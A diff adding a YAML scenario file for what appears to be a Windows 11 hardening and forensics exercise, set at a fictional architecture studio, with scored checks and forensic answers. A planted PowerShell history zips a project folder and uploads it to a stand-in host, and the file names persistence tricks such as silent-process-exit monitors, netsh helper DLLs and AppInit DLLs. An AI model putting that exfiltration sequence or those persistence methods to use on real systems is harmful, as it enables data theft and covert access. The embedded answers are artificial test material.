@@ -1,0 +1,167 @@
+# Hard · Windows 11 Pro architecture-studio PC. Remote Desktop and the print
+# spooler (the plotter) are REQUIRED. Firefox and Thunderbird are the studio's
+# tools and must be updated; LibreOffice opens consultants' spreadsheets. The
+# intruder used Group Policy files, the Default profile and hidden tasks.
+bluefire: 1
+id: windows11-vellum-hard
+name: Vellum & Vane Architects Studio PC
+target: {os: windows, versions: ["11"]}
+difficulty: hard
+seed: 40917
+
+story:
+  company: Vellum & Vane Architects
+  text: |
+    Vellum & Vane is a nine-person architecture studio. This Windows 11 PC in
+    the drawing room holds the current projects, drives the large-format
+    plotter that is shared from it, and is where the principal, Odalys,
+    connects with Remote Desktop in the evenings. Remote Desktop and printing
+    must keep working.
+
+    The studio reads mail in Thunderbird and browses with Firefox; both have
+    to be kept up to date. LibreOffice is installed so that the team can open
+    consultants' cost spreadsheets, which often arrive with macros that
+    nobody should run without being asked.
+
+    A planning application the studio had not yet submitted turned up in a
+    competitor's bid. Around the same time a temporary CAD technician, who
+    left in February, was seen using this PC after hours. New staff accounts
+    are about to be created for two graduates, so anything that would be
+    handed to every new account has to be cleaned up first. Work out what was
+    done, answer the questions on the desktop, and secure the PC without
+    interrupting Remote Desktop, the plotter or the project files.
+
+    Remote-control tools, torrent clients and "PC cleaner" utilities are not
+    allowed on studio machines.
+
+you: {name: juniper}
+users:
+  admins:
+    - {name: odalys, password: "Gable#Cedar71"}
+    - {name: thorne, password: "Mullion!Slate26"}
+  standard: [aurelie, bramwell, cosima, dashiell, elodie, fitz]
+services:
+  critical: [rdp, spooler]
+business_dirs: ['C:\Projects']
+firewall: windows
+packages: {msi_cache: ./installers}
+penalty_points: 6
+engine: {interval: 60, time_limit: 240, stop_penalty: 8, start_button: true}
+
+vars:
+  intruder: {username: true}
+  uphost: {pick_from: [files.bidroom-share.net, drop.planvault.io, sync.arcfolio-cloud.com]}
+  tech: {pick_from: [dashiell, elodie, fitz]}
+  msg: {pick_from: ["send the riverside elevations before the deadline", "the planning portal password is on the plotter", "copy everything tagged final"]}
+  extip: {pick_from: ["203.0.113.91", "198.51.100.64", "192.0.2.201"]}
+  caorg: {pick_from: [Halden Secure Print, Plotline Device Trust, Northarc Signing Office]}
+  ref: {pick_from: [VV-2291, VV-2304, VV-2317]}
+  task: {pick_from: [Plotter Queue Refresh, Font Cache Maintenance, Display Profile Sync]}
+  runname: {pick_from: [OneDriveSetupHelper, TeamsBootstrap, EdgeProfileSync]}
+
+groups:
+  - {id: passwords, title: Password policy, points: 12, mode: proportional}
+  - {id: auditing, title: Audit policy, points: 8, mode: all_or_nothing}
+  - {id: firewall, title: Windows Defender Firewall on for every profile, points: 6, mode: proportional}
+  - {id: spe, title: Silent process exit monitor removed, points: 8, mode: all_or_nothing}
+  - {id: mail, title: Thunderbird protections restored, points: 8, mode: all_or_nothing}
+
+checks:
+  # Forensics
+  - id: fq-pshist
+    type: forensics.evidence
+    points: 7
+    params:
+      question: "Another user's PowerShell history shows the planning application being uploaded. To which host name was it sent? ( EXAMPLE: example.com )"
+      answers: ["${uphost}"]
+      store: file
+      path: "~${tech}/AppData/Roaming/Microsoft/Windows/PowerShell/PSReadLine/ConsoleHost_history.txt"
+      content: "Get-ChildItem C:\\Projects -Recurse -Filter *planning*\r\nCompress-Archive C:\\Projects\\${ref} $env:TEMP\\p.zip\r\nInvoke-WebRequest -Uri https://${uphost}/u -Method Post -InFile $env:TEMP\\p.zip\r\nRemove-Item $env:TEMP\\p.zip\r\n"
+  - {id: fq-ads, type: forensics.ads, points: 7, params: {secret: "${msg}", path: 'C:\Projects\${ref}\issue-sheet.txt', stream: "review", cover: "Issue sheet ${ref}: drawings for planning submission.\r\n"}}
+  - id: fq-gz
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "The plotter software keeps compressed logs under C:\\ProgramData\\PlotStation. One of them shows a print job sent from outside the studio. From which IP address?"
+      answers: ["${extip}"]
+      store: gzip
+      path: 'C:\ProgramData\PlotStation\logs\queue-2026-02-27.log.gz'
+      content: "2026-02-27 18:02:11 job 4471 from 10.3.0.14 user cosima A1 plan ground-floor.pdf\r\n2026-02-27 23:48:52 job 4472 from ${extip} user ${intruder} A0 ${ref}-planning-set.pdf\r\n2026-02-28 08:30:05 job 4473 from 10.3.0.17 user aurelie A3 sketch.pdf\r\n"
+  - id: fq-cert
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "A certificate file was left in C:\\ProgramData\\PlotStation\\certs. What organization (O=) does its subject name?"
+      answers: ["${caorg}"]
+      store: cert
+      path: 'C:\ProgramData\PlotStation\certs\plot-gateway.cer'
+      content: "CN=Plot Gateway, O=${caorg}, OU=Device Signing, C=GB"
+  - id: fq-reg
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "A registry value under the logon screen's own user hive (HKEY_USERS\\.DEFAULT) records which project the intruder was after. What is the project reference? ( EXAMPLE: VV-1000 )"
+      answers: ["${ref}"]
+      store: registry
+      path: 'HKU\.DEFAULT\Software\PlotStation\Cache'
+      name: LastJob
+      content: "${ref} planning set; pulled by ${intruder}"
+
+  # Accounts
+  - {id: rm-intruder, type: user.unauthorized, points: 4, params: {user: "${intruder}"}, after: [fq-gz], early_penalty: 3}
+  - {id: demote-bramwell, type: admin.unauthorized, points: 5, params: {user: bramwell}}
+  - {id: cosima-blank, type: user.empty_password, points: 4, params: {user: cosima}}
+  - {id: fitz-weak, type: user.weak_password, points: 3, params: {user: fitz, password: "Winter2025"}}
+  - {id: guest, type: guest.enabled, points: 3}
+
+  # Policy
+  - {id: pw-length, type: win.secpol, group: passwords, params: {key: MinimumPasswordLength, expect: ">=10", plant: "4"}}
+  - {id: pw-history, type: win.secpol, group: passwords, params: {key: PasswordHistorySize, expect: ">=5", plant: "0"}}
+  - {id: pw-complex, type: win.secpol, group: passwords, params: {key: PasswordComplexity, expect: "1", plant: "0"}}
+  - {id: lockout, type: win.secpol, group: passwords, params: {key: LockoutBadCount, expect: "~^([1-9]|10)$", plant: "0"}}
+  - {id: au-logon, type: win.audit, group: auditing, params: {subcategory: Logon}}
+  - {id: au-cred, type: win.audit, group: auditing, params: {subcategory: Credential Validation}}
+  - {id: au-proc, type: win.audit, group: auditing, params: {subcategory: Process Creation, expect: "~Success"}}
+
+  # Group Policy files (the registry alone is not enough)
+  - {id: gpo-aie-m, type: win.gpo_registry, points: 6, params: {scope: machine, key: 'Software\Policies\Microsoft\Windows\Installer', name: AlwaysInstallElevated, plant: "1", expect: "0", default: "0", label: "Local Group Policy no longer installs every package with SYSTEM rights (computer)"}}
+  - {id: gpo-aie-u, type: win.gpo_registry, points: 6, params: {scope: user, key: 'Software\Policies\Microsoft\Windows\Installer', name: AlwaysInstallElevated, plant: "1", expect: "0", default: "0", label: "Local Group Policy no longer installs every package with SYSTEM rights (user)"}}
+  - {id: gpo-winrm, type: win.gpo_registry, points: 5, params: {scope: machine, key: 'Software\Policies\Microsoft\Windows\WinRM\Service', name: AllowUnencryptedTraffic, plant: "1", expect: "0", default: "0", label: "Local Group Policy no longer lets WinRM accept unencrypted traffic"}}
+
+  # Handed to every new account
+  - {id: def-run, type: win.default_profile, points: 7, params: {key: 'Software\Microsoft\Windows\CurrentVersion\Run', name: "${runname}", plant: 'C:\ProgramData\Microsoft\${runname}\${runname}.exe /background', label: "The Default profile no longer starts an unknown program for every new account"}}
+  - {id: def-motw, type: win.default_profile, points: 5, params: {key: 'Software\Microsoft\Windows\CurrentVersion\Policies\Attachments', name: SaveZoneInformation, type: REG_DWORD, plant: "1", expect: "2", label: "New accounts keep the downloaded-from-the-internet mark on attachments again"}}
+
+  # Persistence
+  - {id: com-task, type: win.task_com, points: 8, params: {task: '\Microsoft\Windows\Maintenance\${task}', clsid: "{6E3B9A71-4C2D-4F85-A0B3-9D1C7E52F864}", dll: 'C:\ProgramData\Microsoft\Windows\Caches\plotsvc64.dll', label: "Hidden scheduled task with a COM handler action removed"}}
+  - {id: bits, type: win.bits_job, points: 6, params: {name: "PlotStation Font Update"}}
+  - {id: netsh, type: win.registry, points: 6, params: {title: "Unknown netsh helper DLL registered", key: 'HKLM\SOFTWARE\Microsoft\NetSh', value: plotnet, type: REG_SZ, plant: 'C:\ProgramData\PlotStation\plotnet.dll', expect: "none", default: "none"}}
+  - {id: spe-monitor, type: win.registry, group: spe, params: {title: "Silent process exit monitor launches a program when Notepad closes", key: 'HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\SilentProcessExit\notepad.exe', value: MonitorProcess, type: REG_SZ, plant: 'C:\ProgramData\PlotStation\plotwatch.exe', expect: "none", default: "none"}}
+  - {id: spe-flag, type: win.registry, group: spe, params: {title: "Image File Execution Options turn on exit monitoring for Notepad", key: 'HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\notepad.exe', value: GlobalFlag, plant: "512", expect: "!=512", default: "0"}}
+  - {id: appinit, type: win.registry, points: 5, params: {title: "AppInit DLLs are loaded into every program", key: 'HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows', value: LoadAppInit_DLLs, plant: "1", expect: "0", default: "0"}}
+
+  # Protection
+  - {id: uac, type: win.uac, points: 4}
+  - {id: fw-domain, type: win.firewall_profile, group: firewall, params: {profile: domain}}
+  - {id: fw-private, type: win.firewall_profile, group: firewall, params: {profile: private}}
+  - {id: fw-public, type: win.firewall_profile, group: firewall, params: {profile: public}}
+  - {id: defender-rt, type: win.defender, points: 4, params: {setting: realtime}}
+  - {id: rdp-nla, type: win.rdp_nla, points: 4}
+  - {id: wdigest, type: win.registry, points: 4, params: {title: "WDigest keeps plaintext passwords in memory", key: 'HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest', value: UseLogonCredential, expect: "0", plant: "1", default: "0"}}
+
+  # Applications
+  - {id: old-firefox, type: program.outdated, points: 5, params: {name: "Firefox", min_version: "128.0", installer: "Firefox Setup 102.15.0esr"}}
+  - {id: ff-cfg, type: mozilla.pref, points: 6, params: {file: 'C:\Program Files\Mozilla Firefox\mozilla.cfg', key: security.tls.version.min, expect: ">=3", plant: "1", default: "3", label: "Firefox no longer forced to accept TLS 1.0"}}
+  - {id: old-tbird, type: program.outdated, points: 5, params: {name: "Thunderbird", min_version: "128.0", installer: "Thunderbird Setup 115.18.0"}}
+  - {id: tb-remote, type: mozilla.pref, group: mail, params: {app: Thunderbird, file: 'C:\Program Files\Mozilla Thunderbird\defaults\pref\studio.js', key: mailnews.message_display.disable_remote_image, expect: "true", plant: "false", default: "true", label: "Thunderbird blocks remote content again"}}
+  - {id: tb-phish, type: mozilla.pref, group: mail, params: {app: Thunderbird, file: 'C:\Program Files\Mozilla Thunderbird\defaults\pref\studio.js', key: mail.phishing.detection.enabled, expect: "true", plant: "false", default: "true", label: "Thunderbird scam detection back on"}}
+  - {id: lo-macro, type: libreoffice.setting, points: 6, params: {user: odalys, node: /org.openoffice.Office.Common/Security/Scripting, prop: MacroSecurityLevel, expect: ">=2", plant: "0", default: "2", label: "LibreOffice macro security for the principal is no longer Low"}}
+  - {id: edge-ss, type: win.chrome_setting, points: 4, params: {browser: edge, label: "Microsoft Defender SmartScreen on in Edge", pref: smartscreen.enabled, expect: "true", plant: "false", policy: SmartScreenEnabled, policy_expect: "1"}}
+
+  # Software and files
+  - {id: no-vnc, type: program.prohibited, points: 4, params: {name: "TightVNC"}}
+  - {id: no-torrent, type: program.prohibited, points: 4, params: {name: "qBittorrent"}}
+  - {id: no-cleaner, type: program.prohibited, points: 3, params: {name: "CCleaner"}}
+  - {id: no-remreg, type: service.prohibited, points: 3, params: {service: remote-registry}}
+  - {id: rm-logins, type: file.prohibited, points: 3, params: {path: "~aurelie/Desktop/planning-portal-logins.txt", kind: passwords}}
+  - {id: keep-drawings, type: file.required, points: -6, params: {path: 'C:\Projects\${ref}\site-plan-rev-c.pdf', kind: document}}
